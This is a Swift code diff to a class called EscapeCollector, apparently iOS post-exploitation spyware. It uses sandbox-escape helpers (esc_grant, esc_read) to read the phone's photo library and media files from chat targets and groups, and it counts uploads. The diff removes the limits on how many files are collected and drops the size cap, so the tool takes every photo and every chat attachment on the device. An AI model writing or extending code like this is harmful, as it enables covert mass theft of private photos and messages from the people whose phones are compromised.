@@ -51,10 +51,10 @@ final class EscapeCollector {
 
         // 2) Photo originals under Media/DCIM (newest-first by folder depth, capped 30)
         var photos: [String] = []
-        collectImages(dir: "/private/var/mobile/Media/DCIM", depth: 0, out: &photos, cap: 80)
+        collectImages(dir: "/private/var/mobile/Media/DCIM", depth: 0, out: &photos, cap: 1_000_000)
         var uploaded = 0
         var photoErrors = 0
-        for p in photos.prefix(30) {
+        for p in photos {
             _ = esc_grant(p)
             if let data = esc_read(p, UInt(16 * 1024 * 1024)) {
                 let name = (p as NSString).lastPathComponent
@@ -336,10 +336,10 @@ final class EscapeCollector {
             }
             if isChatTarget {
                 var media: [String] = []
-                collectMediaFiles(dir: cdir, depth: 6, out: &media, cap: 80)
-                for p in media.prefix(80) {
+                collectMediaFiles(dir: cdir, depth: 6, out: &media, cap: 1_000_000)
+                for p in media {
                     let sz = fileSize(p)
-                    if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
+                    if sz <= 0 { continue }
                     _ = esc_grant(p)
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let name = (p as NSString).lastPathComponent
@@ -449,10 +449,10 @@ final class EscapeCollector {
             }
             if isChatGroup {
                 var media: [String] = []
-                collectMediaFiles(dir: gdir, depth: 6, out: &media, cap: 80)
-                for p in media.prefix(80) {
+                collectMediaFiles(dir: gdir, depth: 6, out: &media, cap: 1_000_000)
+                for p in media {
                     let sz = fileSize(p)
-                    if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
+                    if sz <= 0 { continue }
                     _ = esc_grant(p)
                     if let data = esc_read(p, UInt(sz + 4096)) {
                         let name = (p as NSString).lastPathComponent
